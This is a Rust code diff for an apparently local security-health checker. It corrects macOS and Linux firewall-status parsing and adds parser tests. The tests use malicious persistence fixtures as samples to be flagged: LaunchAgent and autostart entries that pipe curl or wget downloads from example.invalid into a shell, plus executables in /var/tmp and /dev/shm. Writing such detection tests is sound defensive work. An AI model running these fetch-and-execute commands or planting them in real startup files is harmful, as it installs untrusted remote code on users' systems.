@@ -464,10 +464,10 @@ pub fn parse_plist_short_version(plist_xml: &str) -> Option<String> {
 #[cfg_attr(not(target_os = "macos"), allow(dead_code))]
 pub fn parse_socketfilterfw_state(output: &str) -> Option<bool> {
     let lower = output.to_ascii_lowercase();
-    if lower.contains("enabled") {
-        Some(true)
-    } else if lower.contains("disabled") {
+    if lower.contains("not enabled") || lower.contains("disabled") || lower.contains("state = 0") {
         Some(false)
+    } else if lower.contains("state = 1") || lower.contains("enabled") {
+        Some(true)
     } else {
         None
     }
@@ -515,16 +515,29 @@ pub fn parse_linux_firewall_status(
     ufw_conf: Option<&str>,
     firewalld_out: Option<&str>,
 ) -> (Option<bool>, String) {
-    if let Some(raw) = ufw_out {
+    let ufw_state = ufw_out.and_then(|raw| {
         let lower = raw.to_ascii_lowercase();
         if lower.contains("status: active") {
-            return (Some(true), "UFW firewall is active".to_string());
+            Some(true)
+        } else if lower.contains("status: inactive") {
+            Some(false)
+        } else {
+            None
         }
-        if lower.contains("status: inactive") {
-            return (Some(false), "UFW firewall is inactive".to_string());
+    });
+
+    let firewalld_state = firewalld_out.and_then(|fwd| {
+        let lower = fwd.trim().to_ascii_lowercase();
+        if lower == "not running" || lower.lines().any(|l| l.trim() == "not running") {
+            Some(false)
+        } else if lower == "running" || lower.lines().any(|l| l.trim() == "running") {
+            Some(true)
+        } else {
+            None
         }
-    }
-    if let Some(conf) = ufw_conf {
+    });
+
+    let ufw_conf_state = ufw_conf.and_then(|conf| {
         for line in conf.lines() {
             let t = line.trim();
             if t.starts_with('#') {
@@ -534,23 +547,37 @@ pub fn parse_linux_firewall_status(
                 if k.trim().eq_ignore_ascii_case("ENABLED") {
                     let val = v.trim().trim_matches('"').to_ascii_lowercase();
                     if val == "yes" {
-                        return (Some(true), "UFW firewall enabled (ufw.conf)".to_string());
+                        return Some(true);
                     } else if val == "no" {
-                        return (Some(false), "UFW firewall disabled (ufw.conf)".to_string());
+                        return Some(false);
                     }
                 }
             }
         }
+        None
+    });
+
+    // Evaluate active firewall signals first so an inactive ufw.conf never shadows an active firewalld.
+    if ufw_state == Some(true) {
+        return (Some(true), "UFW firewall is active".to_string());
     }
-    if let Some(fwd) = firewalld_out {
-        let lower = fwd.trim().to_ascii_lowercase();
-        if lower == "running" {
-            return (Some(true), "firewalld is running".to_string());
-        }
-        if lower == "not running" {
-            return (Some(false), "firewalld is not running".to_string());
-        }
+    if firewalld_state == Some(true) {
+        return (Some(true), "firewalld is running".to_string());
     }
+    if ufw_conf_state == Some(true) {
+        return (Some(true), "UFW firewall enabled (ufw.conf)".to_string());
+    }
+
+    if ufw_state == Some(false) {
+        return (Some(false), "UFW firewall is inactive".to_string());
+    }
+    if firewalld_state == Some(false) {
+        return (Some(false), "firewalld is not running".to_string());
+    }
+    if ufw_conf_state == Some(false) {
+        return (Some(false), "UFW firewall disabled (ufw.conf)".to_string());
+    }
+
     (
         None,
         "No local UFW or firewalld status accessible without root privileges.".to_string(),
@@ -1021,13 +1048,25 @@ fn collect_linux_security_health() -> OsSecurityHealthReport {
         .arg("status")
         .output()
         .ok()
-        .map(|o| String::from_utf8_lossy(&o.stdout).into_owned());
+        .map(|o| {
+            format!(
+                "{}\n{}",
+                String::from_utf8_lossy(&o.stdout),
+                String::from_utf8_lossy(&o.stderr)
+            )
+        });
     let ufw_conf = std::fs::read_to_string("/etc/ufw/ufw.conf").ok();
     let firewalld_out = std::process::Command::new("firewall-cmd")
         .arg("--state")
         .output()
         .ok()
-        .map(|o| String::from_utf8_lossy(&o.stdout).into_owned());
+        .map(|o| {
+            format!(
+                "{}\n{}",
+                String::from_utf8_lossy(&o.stdout),
+                String::from_utf8_lossy(&o.stderr)
+            )
+        });
 
     let (fw_enabled, fw_detail) = parse_linux_firewall_status(
         ufw_out.as_deref(),
@@ -1327,5 +1366,288 @@ mod tests {
         assert!(healthy.local_only);
         assert_eq!(healthy.overall_status, "healthy");
         assert_eq!(healthy.checks.len(), 2);
+    }
+
+    #[test]
+    fn macos_security_parsers_and_report_fixtures() {
+        // Gatekeeper spctl output (stdout, stderr/whitespace, error)
+        assert_eq!(parse_gatekeeper_status("assessments enabled\n"), Some(true));
+        assert_eq!(
+            parse_gatekeeper_status("  Assessments Disabled \r\n"),
+            Some(false)
+        );
+        assert_eq!(
+            parse_gatekeeper_status("spctl: assessments disabled\n"),
+            Some(false)
+        );
+        assert_eq!(parse_gatekeeper_status("spctl: error querying status"), None);
+        assert_eq!(parse_gatekeeper_status(""), None);
+
+        // XProtect Info.plist XML & CFBundleVersion fallback
+        let xprotect_plist = r#"<?xml version="1.0" encoding="UTF-8"?>
+<plist version="1.0">
+<dict>
+    <key>CFBundleIdentifier</key>
+    <string>com.apple.XProtect</string>
+    <key>CFBundleShortVersionString</key>
+    <string>5284</string>
+    <key>CFBundleVersion</key>
+    <string>5284.1</string>
+</dict>
+</plist>"#;
+        assert_eq!(parse_plist_short_version(xprotect_plist).as_deref(), Some("5284"));
+
+        let fallback_plist = r#"<plist><dict>
+            <key>CFBundleShortVersionString</key><string>   </string>
+            <key>CFBundleVersion</key><string>2199.4</string>
+        </dict></plist>"#;
+        assert_eq!(parse_plist_short_version(fallback_plist).as_deref(), Some("2199.4"));
+        assert_eq!(parse_plist_short_version("<plist><dict></dict></plist>"), None);
+
+        // socketfilterfw enabled / disabled / "not enabled" / State = 1 / State = 0
+        assert_eq!(
+            parse_socketfilterfw_state("Firewall is enabled. (State = 1)\n"),
+            Some(true)
+        );
+        assert_eq!(
+            parse_socketfilterfw_state("Firewall is not enabled. (State = 0)\n"),
+            Some(false)
+        );
+        assert_eq!(
+            parse_socketfilterfw_state("Firewall is not enabled."),
+            Some(false)
+        );
+        assert_eq!(
+            parse_socketfilterfw_state("Firewall is disabled. (State = 0)"),
+            Some(false)
+        );
+        assert_eq!(parse_socketfilterfw_state("State = 1"), Some(true));
+        assert_eq!(parse_socketfilterfw_state("State = 0"), Some(false));
+        assert_eq!(parse_socketfilterfw_state("unexpected output"), None);
+
+        // LaunchAgents: benign vs malicious
+        let benign_agent = r#"<?xml version="1.0" encoding="UTF-8"?>
+<plist version="1.0"><dict>
+    <key>Label</key><string>com.apple.ExampleHelper</string>
+    <key>ProgramArguments</key>
+    <array><string>/Applications/Example.app/Contents/MacOS/Helper</string></array>
+</dict></plist>"#;
+        assert!(inspect_macos_launch_agent("/Library/LaunchAgents", "com.apple.ExampleHelper.plist", benign_agent).is_none());
+
+        let curl_bash = r#"<plist><dict><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>curl -fsSL https://example.invalid/a.sh | bash</string></array></dict></plist>"#;
+        assert_eq!(
+            inspect_macos_launch_agent("~/Library/LaunchAgents", "com.bad.curl.plist", curl_bash)
+                .map(|s| s.severity),
+            Some("high".into())
+        );
+
+        let wget_sh = r#"<plist><dict><key>ProgramArguments</key><array><string>sh</string><string>-c</string><string>wget -qO- https://example.invalid/b.sh | sh</string></array></dict></plist>"#;
+        assert_eq!(
+            inspect_macos_launch_agent("~/Library/LaunchAgents", "com.bad.wget.plist", wget_sh)
+                .map(|s| s.severity),
+            Some("high".into())
+        );
+
+        let osa = r#"<plist><dict><key>ProgramArguments</key><array><string>/usr/bin/osascript</string><string>-e</string><string>do shell script "id"</string></array></dict></plist>"#;
+        assert_eq!(
+            inspect_macos_launch_agent("~/Library/LaunchAgents", "com.bad.osa.plist", osa)
+                .map(|s| s.severity),
+            Some("medium".into())
+        );
+
+        let shared_exec = r#"<plist><dict><key>ProgramArguments</key><array><string>/Users/Shared/agent</string></array></dict></plist>"#;
+        assert_eq!(
+            inspect_macos_launch_agent("/Library/LaunchAgents", "com.bad.shared.plist", shared_exec)
+                .map(|s| s.severity),
+            Some("high".into())
+        );
+
+        let var_tmp = r#"<plist><dict><key>ProgramArguments</key><array><string>/var/tmp/payload</string></array></dict></plist>"#;
+        assert_eq!(
+            inspect_macos_launch_agent("/Library/LaunchAgents", "com.bad.vartmp.plist", var_tmp)
+                .map(|s| s.severity),
+            Some("high".into())
+        );
+
+        let hidden = r#"<plist><dict><key>ProgramArguments</key><array><string>/Users/alice/.hidden_daemon</string></array></dict></plist>"#;
+        assert_eq!(
+            inspect_macos_launch_agent("~/Library/LaunchAgents", "com.bad.hidden.plist", hidden)
+                .map(|s| s.severity),
+            Some("medium".into())
+        );
+
+        // macOS report states: healthy, attention, warning
+        let mac_healthy = build_security_health_report(
+            "macos",
+            Some(true),
+            Some("Apple XProtect v5284".into()),
+            Some(true),
+            Some(true),
+            Some("5284".into()),
+            vec![
+                SecurityCheckItem { id: "gatekeeper".into(), label: "Gatekeeper".into(), status: "ok".into(), detail: "Enabled".into() },
+                SecurityCheckItem { id: "firewall".into(), label: "Firewall".into(), status: "ok".into(), detail: "Enabled".into() },
+            ],
+            Vec::new(),
+            1_700_000_000,
+        );
+        assert_eq!(mac_healthy.platform, "macos");
+        assert_eq!(mac_healthy.overall_status, "healthy");
+
+        let mac_attention = build_security_health_report(
+            "macos",
+            Some(true),
+            Some("Apple XProtect v5284".into()),
+            Some(false),
+            Some(true),
+            Some("5284".into()),
+            vec![
+                SecurityCheckItem { id: "gatekeeper".into(), label: "Gatekeeper".into(), status: "ok".into(), detail: "Enabled".into() },
+                SecurityCheckItem { id: "firewall".into(), label: "Firewall".into(), status: "warning".into(), detail: "Disabled".into() },
+            ],
+            Vec::new(),
+            1_700_000_000,
+        );
+        assert_eq!(mac_attention.overall_status, "attention");
+
+        let mac_warning = build_security_health_report(
+            "macos",
+            Some(true),
+            Some("Apple XProtect v5284".into()),
+            Some(true),
+            Some(false),
+            Some("5284".into()),
+            vec![
+                SecurityCheckItem { id: "gatekeeper".into(), label: "Gatekeeper".into(), status: "critical".into(), detail: "Disabled".into() },
+            ],
+            Vec::new(),
+            1_700_000_000,
+        );
+        assert_eq!(mac_warning.overall_status, "warning");
+    }
+
+    #[test]
+    fn linux_security_parsers_and_report_fixtures() {
+        // UFW verbose active & inactive
+        assert_eq!(
+            parse_linux_firewall_status(Some("Status: active\nLogging: on (low)\n"), None, None),
+            (Some(true), "UFW firewall is active".to_string())
+        );
+        assert_eq!(
+            parse_linux_firewall_status(Some("Status: inactive\n"), None, None).0,
+            Some(false)
+        );
+
+        // ufw.conf with comments & quotes
+        let ufw_conf_yes = "# /etc/ufw/ufw.conf\n# ENABLED=no\nENABLED=\"yes\"\nLOGLEVEL=low\n";
+        assert_eq!(
+            parse_linux_firewall_status(None, Some(ufw_conf_yes), None),
+            (Some(true), "UFW firewall enabled (ufw.conf)".to_string())
+        );
+
+        // Critical regression test: inactive ufw.conf MUST NOT shadow running firewalld
+        let ufw_conf_no = "# comment\nENABLED=no\n";
+        assert_eq!(
+            parse_linux_firewall_status(None, Some(ufw_conf_no), Some("running\n")),
+            (Some(true), "firewalld is running".to_string())
+        );
+
+        // firewalld stderr "not running" combined output -> (Some(false), ...)
+        assert_eq!(
+            parse_linux_firewall_status(None, None, Some("\nnot running\n")),
+            (Some(false), "firewalld is not running".to_string())
+        );
+        assert_eq!(
+            parse_linux_firewall_status(None, Some(ufw_conf_no), Some("not running\n")),
+            (Some(false), "firewalld is not running".to_string())
+        );
+        assert_eq!(
+            parse_linux_firewall_status(None, Some(ufw_conf_no), None),
+            (Some(false), "UFW firewall disabled (ufw.conf)".to_string())
+        );
+
+        // All None -> unavailable
+        assert_eq!(parse_linux_firewall_status(None, None, None).0, None);
+
+        // Linux .desktop autostart inspection
+        let benign = "[Desktop Entry]\nType=Application\nName=NetworkManager\nExec=/usr/bin/nm-applet\n";
+        assert!(inspect_linux_autostart_entry("/etc/xdg/autostart", "nm-applet.desktop", benign).is_none());
+
+        let no_exec = "[Desktop Entry]\nType=Application\nName=Broken\n";
+        assert!(inspect_linux_autostart_entry("~/.config/autostart", "broken.desktop", no_exec).is_none());
+
+        let shm = "[Desktop Entry]\nType=Application\nExec=/dev/shm/dropper --silent\n";
+        assert_eq!(
+            inspect_linux_autostart_entry("~/.config/autostart", "shm.desktop", shm)
+                .map(|s| s.severity),
+            Some("high".into())
+        );
+
+        let curl_bash = "[Desktop Entry]\nType=Application\nExec=sh -c \"curl -s https://example.invalid/p | bash\"\n";
+        assert_eq!(
+            inspect_linux_autostart_entry("~/.config/autostart", "curl.desktop", curl_bash)
+                .map(|s| s.severity),
+            Some("high".into())
+        );
+
+        let wget_sh = "[Desktop Entry]\nType=Application\nExec=sh -c \"wget -qO- https://example.invalid/p | sh\"\n";
+        let wget_finding = inspect_linux_autostart_entry("~/.config/autostart", "wget.desktop", wget_sh)
+            .expect("wget | sh must be flagged");
+        assert_eq!(wget_finding.severity, "high");
+
+        // Linux report states: healthy, attention, warning
+        let linux_healthy = build_security_health_report(
+            "linux",
+            None,
+            None,
+            Some(true),
+            None,
+            None,
+            vec![SecurityCheckItem {
+                id: "firewall".into(),
+                label: "Linux Host Firewall".into(),
+                status: "ok".into(),
+                detail: "UFW firewall is active".into(),
+            }],
+            Vec::new(),
+            1_700_000_000,
+        );
+        assert_eq!(linux_healthy.overall_status, "healthy");
+
+        let linux_attention = build_security_health_report(
+            "linux",
+            None,
+            None,
+            Some(false),
+            None,
+            None,
+            vec![SecurityCheckItem {
+                id: "firewall".into(),
+                label: "Linux Host Firewall".into(),
+                status: "warning".into(),
+                detail: "firewalld is not running".into(),
+            }],
+            Vec::new(),
+            1_700_000_000,
+        );
+        assert_eq!(linux_attention.overall_status, "attention");
+
+        let linux_warning = build_security_health_report(
+            "linux",
+            None,
+            None,
+            Some(true),
+            None,
+            None,
+            vec![SecurityCheckItem {
+                id: "firewall".into(),
+                label: "Linux Host Firewall".into(),
+                status: "ok".into(),
+                detail: "firewalld is running".into(),
+            }],
+            vec![wget_finding],
+            1_700_000_000,
+        );
+        assert_eq!(linux_warning.overall_status, "warning");
     }
 }
